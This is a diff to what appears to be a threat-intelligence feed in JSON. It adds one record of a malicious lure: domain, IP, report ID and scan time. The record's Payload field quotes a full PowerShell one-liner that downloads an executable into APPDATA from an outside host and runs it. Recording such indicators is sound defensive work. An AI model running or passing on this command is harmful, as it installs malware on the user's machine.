@@ -69,5 +69,29 @@
     ],
     "ReportId": "cmx6ypwnr0dkc0oml6lass6cj",
     "ScannedAt": "2026-12-03T02:55:39.751000+00:00"
+  },
+  {
+    "UrlDomain": "admwifi.datavalet.io",
+    "DeliveryUrl": [
+      "woodland-furniture.com"
+    ],
+    "PayloadUrl": [
+      "https://woodland-furniture.com"
+    ],
+    "IP": [
+      "184.107.91.185"
+    ],
+    "Related": [
+      {
+        "Value": "iture.com",
+        "Type": "Discovered"
+      }
+    ],
+    "Payload": "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"https://woodland-furniture[.]com\"; if (Test-Path $p) { Start-Process $p }; exit",
+    "ResolvedDownloadUrl": [
+      "https://woodland-furniture.com"
+    ],
+    "ReportId": "cmx6z7bhr0dnl0oml6ifg6cl5",
+    "ScannedAt": "2026-12-03T03:09:12.132000+00:00"
   }
 ]
